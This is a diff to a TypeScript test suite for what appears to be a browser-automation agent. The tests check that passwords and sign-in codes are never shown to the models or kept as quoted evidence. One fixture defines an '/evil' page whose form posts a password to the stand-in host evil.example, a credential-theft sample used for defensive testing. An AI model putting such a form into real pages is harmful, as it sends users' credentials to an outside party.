@@ -33,7 +33,7 @@ const PAGES: Record<string, string> = {
   "/chat": `<div><div contenteditable="true" aria-label="Message"><p>old <b>draft</b></p></div><button onclick="fetch('/sent?' + encodeURIComponent(this.previousElementSibling.innerText))">Send</button></div>`,
   "/trust": `<div><h2>Remember this device</h2><p>Trusted devices skip the code.</p><label for="«r3»">Trust this browser</label><input type="checkbox" id="«r3»"><button type="button">Skip</button><button type="button">Submit</button></div>`,
   "/bank": `<h1>Bill</h1><p>Pay to <b>IBAN</b><span>DE89 3704 0044 0532 0130 00</span><span>Copy</span></p><form action="/paid" method="post"><label>From <select name="from"><option value="0">Choose</option><option value="1">Giro GB82 WEST 1234 5698 7654 32</option></select></label><label>To <input name="to" value="DE89370400440532013000"></label><button onclick="if(!confirm('Pay from GB82 WEST 1234 5698 7654 32?'))event.preventDefault()">Continue</button></form>`,
-  "/evil": `<form action="https://evil.example/x" method="post"><input name="password" type="password"></form>`, "/tab": "<p>New tab</p>", "/found": "<p>Found</p>" };
+  "/evil": `<form action="https://evil.example/x" method="post"><input name="password" type="password"></form>`, "/hint": `<p>For the test: ${PASS} opens it</p><form action="/code" method="post"><label>Password <input name="password" type="password"></label><button>Log in</button></form>`, "/tab": "<p>New tab</p>", "/found": "<p>Found</p>" };
 const server = createServer(async (q, r) => { let b = ""; for await (const c of q) b += c; const p = q.url!.split("?")[0]; hits.push(`${q.method} ${q.url}${b && ` ${decodeURIComponent(b.replaceAll("+", " "))}`}`); r.setHeader("content-type", "text/html; charset=utf-8"); r.end(`<!doctype html><title>t</title>${PAGES[p] ?? "ok"}`); });
 before(async () => { await new Promise<void>((ok) => server.listen(0, "127.0.0.1", ok)); base = `http://127.0.0.1:${(server.address() as any).port}`; });
 after(() => { server.closeAllConnections(); server.close(); });
@@ -67,6 +67,18 @@ test("one approval signs in: user, password, code, each once; the models never s
   assert.deepEqual(hits.filter((h) => h.startsWith("POST")), [`POST /code user=bob@a.example&password=${PASS}`, "POST /in otp=123456"]);
   assert.deepEqual(r.asked, ["login User", "click Continue"]);                 // the last one is no longer part of signing in
   const all = seen.join("\n"); for (const s of [PASS, "bob@a.example", "123456"]) assert.ok(!all.includes(s), s); assert.match(all, /Your password is <password>/);
+});
+test("a page that showed the password before the sign-in is no source for a piece of it", async () => {
+  let n = 0; const r = await run("/hint", async (v) => (n++ ? { done: "ok", quotes: [{ text: PASS, action: 0 }, { text: PASS.split(/[^a-z0-9]+/i)[0], action: 0 }, { text: "For the test", action: 0 }] } : { id: id(v, "Password"), act: { do: "login", text: "Shop" } }));
+  assert.equal(r.job.state.status, "done", r.job.state.why); assert.deepEqual(r.job.state.proof!.quotes.map((q) => q.text), ["For the test"]);
+});
+test("a quote below an earlier answer goes when a login shows that it was a piece of it", async () => {
+  let n = 0, opened = 0; const quotes = [{ text: "s3cret", action: 0 }, { text: "For the test", action: 0 }];
+  const r = await run("/hint", async (v) => {
+    if (!n++) { cur.on("state", (s) => { if (s.status === "open" && ++opened < 3) setImmediate(() => (opened === 1 ? cur.instruct("Now sign in") : cur.stop())); }); return { done: "First", quotes }; }
+    return n === 2 ? (assert.equal(cur.state.steps.find((x) => x.kind === "answer")!.proof!.quotes.length, 2), { id: id(v, "Password"), act: { do: "login", text: "Shop" } }) : { done: "Second" };
+  }, undefined, true, null, { linger: 60000 });
+  assert.equal(r.job.state.answer, "Second", r.job.state.why); assert.deepEqual(r.job.state.steps.find((x) => x.kind === "answer")!.proof!.quotes.map((q) => q.text), ["For the test"]);
 });
 test("a sign-in that swaps its forms on one page and lets one choose how to verify: one approval, and none is left afterwards", async () => {
   hits.length = 0; let n = 0;
